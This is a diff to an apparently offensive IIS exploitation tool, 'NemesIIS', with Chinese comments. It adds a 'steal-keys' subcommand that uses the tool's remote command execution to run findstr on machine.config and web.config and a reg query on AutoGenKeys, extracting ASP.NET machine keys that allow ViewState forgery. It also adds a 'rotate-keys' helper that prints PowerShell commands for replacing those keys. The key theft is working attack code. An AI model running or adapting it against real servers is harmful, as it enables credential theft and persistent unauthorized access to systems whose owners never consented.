@@ -783,6 +783,87 @@ def cmd_eval(a):
     return 0
 
 
+def cmd_steal_keys(a):
+    """窃取 .NET Machine Keys（machineKey + AutoGenKeys）——自动化"""
+    t = NemesIIS(a.target, a.verbose, a.timeout)
+    if not t.check(a.arch):
+        print("[-] 无可用载体")
+        return 2
+
+    print("[*] 窃取 .NET Machine Keys ...")
+    print("=" * 60)
+
+    found_any = False
+
+    # 1. 读取 machine.config（64位/32位）
+    config_paths = [
+        r"C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config",
+        r"C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config",
+        r"C:\inetpub\wwwroot\web.config",
+    ]
+    for cp in config_paths:
+        cmd = 'findstr /s /i /c:"machineKey" "%s"' % cp
+        res = t.exec_internal(cmd)
+        if res:
+            stdout, _ = res
+            txt = stdout.strip()
+            if txt and "machineKey" in txt.lower():
+                print("\n[+] %s 中的 machineKey:" % cp)
+                print(txt)
+                found_any = True
+
+    # 2. 读取注册表 AutoGenKeys
+    cmd = 'reg query "HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys" /s'
+    res = t.exec_internal(cmd)
+    if res:
+        stdout, _ = res
+        txt = stdout.strip()
+        if txt and ("AutoGenKeys" in txt or "REG_" in txt):
+            print("\n[+] 注册表 AutoGenKeys:")
+            print(txt)
+            found_any = True
+
+    if not found_any:
+        print("\n[-] 未发现 machine keys，可能目标未配置或权限不足")
+        print("    建议手动检查：")
+        print("      C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Config\\machine.config")
+        print('      reg query "HKLM\\SOFTWARE\\Microsoft\\ASP.NET\\4.0.30319.0\\AutoGenKeys" /s')
+        return 1
+    return 0
+
+
+def cmd_rotate_keys(a):
+    """轮换 .NET Machine Keys（生成新 key + 输出替换命令）——自动化"""
+    import secrets
+
+    validation_key = secrets.token_hex(64)   # 128 字符
+    decryption_key = secrets.token_hex(32)   # 64 字符 (AES)
+
+    print("[*] 生成新的 .NET Machine Keys")
+    print("=" * 60)
+    print("[+] validationKey: %s" % validation_key)
+    print("[+] decryptionKey: %s" % decryption_key)
+    print("")
+
+    print("[*] 请在目标服务器上以管理员身份执行以下命令：")
+    print("")
+    print("# 1. 更新 64位 machine.config")
+    print(r"powershell -Command `" + r"`" + r"& { $p='C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Config\machine.config'; $c=Get-Content $p -Raw; $c=$c -replace '<machineKey[^>]*/>', '<machineKey validationKey=\"%s\" decryptionKey=\"%s\" validation=\"SHA1\" decryption=\"AES\" />' -f '%s','%s'; $c | Set-Content $p }`" % (validation_key, decryption_key, validation_key, decryption_key))
+    print("")
+    print("# 2. 更新 32位 machine.config")
+    print(r"powershell -Command `" + r"`" + r"& { $p='C:\Windows\Microsoft.NET\Framework\v4.0.30319\Config\machine.config'; $c=Get-Content $p -Raw; $c=$c -replace '<machineKey[^>]*/>', '<machineKey validationKey=\"%s\" decryptionKey=\"%s\" validation=\"SHA1\" decryption=\"AES\" />' -f '%s','%s'; $c | Set-Content $p }`" % (validation_key, decryption_key, validation_key, decryption_key))
+    print("")
+    print("# 3. 重启 IIS")
+    print("iisreset")
+    print("")
+    print("# 4. 如应用程序有独立 web.config，也需更新其中的 machineKey")
+    print("")
+    print("⚠️  注意：IIS 应用池身份通常没有 HKLM 写权限")
+    print("    rotate-keys 只能生成新 key，需在目标服务器上以 SYSTEM/Administrator")
+    print("    身份手动执行上述命令，否则打补丁后攻击者凭旧 key 仍可伪造 ViewState 重新进入")
+    return 0
+
+
 def cmd_shell(a):
     t = NemesIIS(a.target, a.verbose, a.timeout)
     if not t.check(a.arch):
@@ -1298,6 +1379,14 @@ def build_parser():
     p.add_argument("--expr", required=True, help='VB 表达式，如 System.IO.File.ReadAllText("C:\\\\inetpub\\\\wwwroot\\\\web.config")')
     p.add_argument("--header-out", action="store_true", help="输出走响应头 X-O（base64，iis2shell 风格）")
     p.set_defaults(func=cmd_eval)
+
+    p = sub.add_parser("steal-keys", help="窃取 .NET Machine Keys（machineKey + AutoGenKeys）")
+    common(p)
+    p.set_defaults(func=cmd_steal_keys)
+
+    p = sub.add_parser("rotate-keys", help="轮换 .NET Machine Keys（生成新 key + 输出替换命令）")
+    common(p)
+    p.set_defaults(func=cmd_rotate_keys)
 
     p = sub.add_parser("shell", help="交互式命令（逐条请求，无需回连）")
     common(p)
